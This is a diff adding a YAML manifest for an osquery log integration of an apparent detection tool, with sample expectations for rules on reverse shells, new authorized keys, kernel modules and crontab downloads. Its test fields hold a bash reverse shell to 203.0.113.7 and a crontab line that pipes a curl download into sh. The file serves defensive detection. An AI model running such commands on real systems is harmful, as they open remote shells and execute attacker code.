@@ -1,0 +1,32 @@
+id: osquery
+name: osquery
+version: 1.0.0
+description: >
+  osquery's results log (osqueryd.results.log, JSON lines, differential and
+  snapshot), from the queries in config/logforge.conf: processes, listening
+  ports, logged-in users, kernel modules, crontab and SSH authorized keys, on
+  Linux, macOS and Windows. Rules for programs run from temporary
+  directories, reverse shells, new authorized keys, new kernel modules and
+  new crontab entries. The Logforge Collector can run osqueryd with that
+  configuration (docs/endpoint.md).
+sources:
+  - name: osquery results log
+    service: osquery
+    paths: [/var/log/osquery/osqueryd.results.log, 'C:\Program Files\osquery\log\osqueryd.results.log']
+samples:
+  - file: samples/results.jsonl
+    service: osquery
+    pipeline: osquery-results
+    expect:
+      - contains: added processes
+        fields: {host: web-01, attrs.query: processes, attrs.action: added, attrs.process_path: /tmp/.x/kworker,
+                 attrs.pid: 4242, attrs.ocsf.class_uid: 1007}
+      - contains: reverse
+        fields: {attrs.cmdline: "bash -i >& /dev/tcp/203.0.113.7/4444 0>&1", user_id: www-data}
+      - fields: {attrs.query: authorized_keys, attrs.action: added, attrs.file.path: /root/.ssh/authorized_keys}
+      - fields: {attrs.query: listening_ports, attrs.port: 31337, attrs.ocsf.class_uid: 4001}
+      - fields: {attrs.query: kernel_modules, attrs.module: diamorphine}
+      - fields: {attrs.query: crontab, attrs.command: "curl -s http://203.0.113.7/u.sh | sh"}
+      - fields: {attrs.query: processes, attrs.action: removed, level: info}
+    rules: [osquery-exec-from-tmp, osquery-reverse-shell, osquery-new-authorized-key, osquery-new-kernel-module,
+            osquery-crontab-download, osquery-new-listening-port]
